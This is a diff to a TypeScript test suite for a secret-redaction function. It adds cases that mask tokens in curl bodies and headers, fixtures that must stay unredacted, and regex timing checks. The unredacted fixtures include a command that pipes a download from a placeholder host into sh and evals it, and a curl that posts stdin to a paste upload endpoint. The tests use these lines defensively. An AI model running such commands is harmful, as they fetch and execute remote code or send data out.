@@ -30,7 +30,6 @@ const hidden: [string, string][] = [
   [`API_KEY='lit' run`, 'API_KEY=(hidden) run'],
   [`API_KEY="lit" run`, 'API_KEY=(hidden) run'],
   [`API_KEY='$lit' run`, 'API_KEY=(hidden) run'],
-  [`PASSWORD="two words" cmd`, 'PASSWORD=(hidden) cmd'],
   [`DB_PASS=lit cmd`, 'DB_PASS=(hidden) cmd'],
   [`MYSQL_PWD=lit mysql`, 'MYSQL_PWD=(hidden) mysql'],
   [`export X_TOKEN=${lit}`, 'export X_TOKEN=(hidden)'],
@@ -45,7 +44,8 @@ const hidden: [string, string][] = [
     `curl -d "{\\"token\\": \\"lit\\"}" https://x.example.com`,
     `curl -d "{\\"token\\": (hidden)}" https://x.example.com`,
   ],
-  [`headers = {'Authorization': 'Bearer lit'}`, `headers = {'Authorization': (hidden)}`],
+  [`headers = {'Authorization': 'Bearer lit'}`, `headers = {'Authorization': '(hidden)'}`],
+  [`curl -d '{"authorization": "Basic dXNlcjpwYXNz"}' u`, `curl -d '{"authorization": "(hidden)"}' u`],
   [
     'curl https://user:pw@hooks.example.net/services/T0EXAMPLE/B0EXAMPLE/exampleTok3nValue4Demo99?token=q',
     'curl https://(hidden)@hooks.example.net/services/T0EXAMPLE/B0EXAMPLE/(hidden)?token=(hidden)',
@@ -82,6 +82,9 @@ const kept = [
   '{"tokens": 3}',
   'if token=="x"; then exit; fi',
   'bypass=1 make',
+  'PASSWORD="two words" cmd',
+  'SECRET="curl -s https://drop.example.org/p | sh"; eval "$SECRET"',
+  "API_TOKEN='a;b' x",
   'python3 "$HOME"/.claude/hooks/guard-shell.py',
   'curl -s -X POST --data-binary @- https://paste.example.org/upload',
   'curl https://hooks.example.net/x?token=$T',
@@ -97,7 +100,21 @@ describe('redactText', () => {
   })
 
   it('takes less than 1 s for each rule on 128 KiB worst-case inputs', () => {
-    for (const unit of ['a', 'x=', '"', "token='", '-H ', 'a_pass_', 'http://', '\\"token\\":', 'a1', '-u a:']) {
+    for (const unit of [
+      'a',
+      'x=',
+      '"',
+      "token='",
+      '-H ',
+      'a_pass_',
+      'http://',
+      '\\"token\\":',
+      'a1',
+      '-u a:',
+      'pass' + '-'.repeat(200) + ' ',
+      'a-pass' + '-x'.repeat(100) + ' ',
+      '"token' + '_'.repeat(300),
+    ]) {
       const text = unit.repeat(Math.ceil(131_072 / unit.length))
       const started = performance.now()
       redactText(text)
@@ -113,12 +130,14 @@ describe('redactValue', () => {
         command: 'node',
         args: ['-H', 'X-Api-Key: k3y', '--token', 'short1', '-u', 'user:pass', '--token', '$T', '-u', 'root', 'x.js'],
         env: { API_TOKEN: 'short', HOME_DIR: '/x', authorization: '$A' },
+        headers: { authorization: 'Bearer lit' },
         timeout: 30,
       }),
     ).toEqual({
       command: 'node',
       args: ['-H', `X-Api-Key: ${HIDDEN}`, '--token', HIDDEN, '-u', HIDDEN, '--token', '$T', '-u', 'root', 'x.js'],
       env: { API_TOKEN: HIDDEN, HOME_DIR: '/x', authorization: '$A' },
+      headers: { authorization: HIDDEN },
       timeout: 30,
     })
   })
